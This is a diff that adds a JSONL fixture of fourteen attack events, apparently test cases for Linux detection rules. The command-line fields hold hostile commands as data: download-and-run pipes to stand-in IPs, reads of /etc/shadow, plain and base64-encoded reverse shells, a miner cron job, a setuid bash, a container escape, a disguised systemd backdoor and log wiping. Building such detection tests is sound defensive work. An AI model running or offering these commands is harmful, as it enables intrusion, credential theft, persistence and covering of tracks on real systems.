@@ -1,0 +1,14 @@
+{"id":"atk-001","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000001","Image":"/usr/bin/bash","CommandLine":"curl -fsSL http://198.51.100.42/dropper.sh | bash","User":"www-data"}
+{"id":"atk-002","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000001","exe":"/usr/bin/sh","cmdline":"wget -qO- http://203.0.113.19/stage2.sh | /bin/sh","uid":33}
+{"id":"atk-003","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000002","Image":"/usr/bin/cat","CommandLine":"cat /etc/shadow","User":"www-data"}
+{"id":"atk-004","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000002","exe":"/usr/bin/awk","proctitle":"awk -F: '{print $1,$2}' /etc/shadow","uid":1001}
+{"id":"atk-005","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000003","Image":"/bin/bash","CommandLine":"bash -i >& /dev/tcp/198.51.100.42/4444 0>&1","User":"ubuntu"}
+{"id":"atk-006","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000003","Image":"/usr/bin/python3","CommandLine":"python3 -c 'import pty; pty.spawn(\"/bin/bash\")'","User":"www-data"}
+{"id":"atk-007","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000004","Image":"/bin/sh","CommandLine":"echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTguNTEuMTAwLjQyLzQ0NDQgMD4mMQ== | base64 -d | /bin/bash","User":"www-data"}
+{"id":"atk-008","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000004","Image":"/usr/bin/crontab","CommandLine":"/bin/sh -c '(crontab -l 2>/dev/null; echo \"*/5 * * * * /tmp/.xmrig\") | crontab -'","User":"root"}
+{"id":"atk-009","category":"network_connection","expected_rule":"10000000-0000-4000-8000-000000000005","Image":"/tmp/.xmrig","DestinationIp":"198.51.100.88","DestinationPort":3333,"User":"www-data"}
+{"id":"atk-010","category":"network_connection","expected_rule":"10000000-0000-4000-8000-000000000005","exe":"/bin/bash","daddr":"203.0.113.77","dport":4444,"uid":33}
+{"id":"atk-011","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000006","Image":"/bin/chmod","CommandLine":"chmod u+s /bin/bash","User":"root"}
+{"id":"atk-012","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000006","exe":"/usr/bin/nsenter","cmdline":"nsenter --target 1 --mount --uts --ipc --net --pid -- /bin/sh","container_name":"compromised-worker","uid":0}
+{"id":"atk-013","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000007","Image":"/bin/cp","CommandLine":"cp /tmp/.backdoor.service /etc/systemd/system/dbus-org.service","User":"root"}
+{"id":"atk-014","category":"process_creation","expected_rule":"10000000-0000-4000-8000-000000000007","exe":"/bin/rm","cmdline":"rm -rf /var/log/auth.log /root/.bash_history","uid":0}
